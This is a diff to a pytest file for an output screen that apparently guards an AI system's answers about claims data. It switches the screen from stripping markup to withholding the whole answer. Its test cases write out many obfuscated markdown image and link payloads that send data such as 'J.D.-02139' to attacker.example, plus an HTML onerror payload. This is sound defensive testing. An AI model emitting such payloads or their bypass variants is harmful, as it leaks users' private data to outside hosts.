@@ -38,28 +38,102 @@ def test_an_ssn_pattern_in_the_answer_is_blocked(answer: str) -> None:
     assert "ssn_pattern" in screened.reasons
 
 
-def test_the_seeded_image_attack_is_removed() -> None:
+def test_the_seeded_image_attack_withholds_the_answer() -> None:
     screened = screen(SEEDED_ATTACK)
-    assert not screened.blocked
-    assert "attacker.example" not in screened.text
-    assert "![" not in screened.text
-    assert "Dr. Ada Quinn billed the most." in screened.text
+    assert screened.blocked
+    assert screened.text == BLOCKED_TEXT
+    assert "image" in screened.reasons
+
+
+# Each holds something a markdown or HTML renderer could turn into a request from the
+# user's browser, or into a link. Removing it from the text could build another one, so
+# the whole answer is withheld instead (review 3 found the removal could be bypassed).
+MARKUP = [
+    pytest.param("See [the report](http://evil.test/x?rows=1) for more.", "link", id="link"),
+    pytest.param("Details at https://evil.test/a?b=c today.", "url", id="url"),
+    pytest.param("Details at www.evil.test/a today.", "url", id="www"),
+    pytest.param("Details at evil.test/a?b=c today.", "url", id="host-and-path"),
+    pytest.param("Total <img src=x onerror=alert(1)>1,200 claims.", "html", id="html"),
+    pytest.param("Total claims: <https://evil.test/c?d=1>.", "html", id="autolink"),
+    pytest.param(
+        "Totals. ![s](\nhttps:\\/\\/attacker.example/p.png?d=J.D.-02139)",
+        "image",
+        id="line-break-after-paren",
+    ),
+    pytest.param(
+        "Totals. ![a\nb](https:\\/\\/attacker.example/p.png?d=1)", "image", id="label-on-two-lines"
+    ),
+    pytest.param(
+        "Totals. ![a [b] c](https:&#47;&#47;attacker.example/p.png)",
+        "image",
+        id="nested-brackets-and-entities",
+    ),
+    pytest.param(
+        "Totals.\n\n[a\nb]: https://attacker.example/p.png\n\n![a\nb]",
+        "link",
+        id="reference-on-two-lines",
+    ),
+    pytest.param(
+        "Totals. ![s]<b>(https:&#47;&#47;attacker.example/p.png?d=J.D.)",
+        "image",
+        id="tag-between-label-and-target",
+    ),
+    pytest.param("See [x] (https://attacker.example) now.", "link", id="space-before-paren"),
+    pytest.param("See [x]\n(https://attacker.example) now.", "link", id="newline-before-paren"),
+    pytest.param("See [x][ref] now.", "link", id="full-reference"),
+    pytest.param("Visit https:\\/\\/attacker.example today.", "escape", id="escaped-slashes"),
+    pytest.param("Visit https&#58;//attacker.example today.", "escape", id="entity"),
+    pytest.param(
+        "Total 1,200.\N{ZERO WIDTH SPACE}![s](https://attacker.example/p.png)",
+        "image",
+        id="after-a-format-character",
+    ),
+    pytest.param(
+        "Total 1,200.]\N{ZERO WIDTH SPACE}(https://attacker.example/p.png)",
+        "link",
+        id="joined-by-removing-a-format-character",
+    ),
+    pytest.param(
+        "See \N{FULLWIDTH LEFT SQUARE BRACKET}x\N{FULLWIDTH RIGHT SQUARE BRACKET}"
+        "\N{FULLWIDTH LEFT PARENTHESIS}https://attacker.example"
+        "\N{FULLWIDTH RIGHT PARENTHESIS} now.",
+        "link",
+        id="fullwidth",
+    ),
+]
+
+
+@pytest.mark.parametrize(("answer", "kind"), MARKUP)
+def test_links_images_urls_html_and_escapes_withhold_the_whole_answer(
+    answer: str, kind: str
+) -> None:
+    screened = screen(answer)
+    assert screened.blocked
+    assert screened.text == BLOCKED_TEXT
+    assert kind in screened.reasons
 
 
 @pytest.mark.parametrize(
-    ("answer", "kept", "gone"),
+    "answer",
     [
-        ("See [the report](http://evil.test/x?rows=1) for more.", "the report", "evil.test"),
-        ("Details at https://evil.test/a?b=c today.", "today", "evil.test"),
-        ("Details at www.evil.test/a today.", "today", "evil.test"),
-        ("Total <img src=x onerror=alert(1)>1,200 claims.", "1,200 claims", "onerror"),
+        "Fewer than 11 (<11) members in 3 counties; 2 of them had <= 5.",
+        "Johnson & Johnson [sic] paid 2:1 more in Q3 2025 (see the table).",
+        "The rate rose 4.5% to 1,234.50 dollars a claim, about 1.2k in all.",
+        "J.D. of Springfield, MA 01103, saw Dr. A. Quinn on 2025-03-01.",
     ],
 )
-def test_links_urls_and_html_are_removed(answer: str, kept: str, gone: str) -> None:
+def test_text_that_only_resembles_markup_passes_unchanged(answer: str) -> None:
     screened = screen(answer)
-    assert kept in screened.text
-    assert gone not in screened.text
     assert not screened.blocked
+    assert screened.text == answer
+    assert screened.reasons == ()
+
+
+def test_format_characters_are_removed_and_recorded() -> None:
+    screened = screen("Acme\N{ZERO WIDTH SPACE} had 1,234\N{RIGHT-TO-LEFT MARK} claims.")
+    assert not screened.blocked
+    assert screened.text == "Acme had 1,234 claims."
+    assert screened.reasons == ("format_character",)
 
 
 @pytest.mark.parametrize(
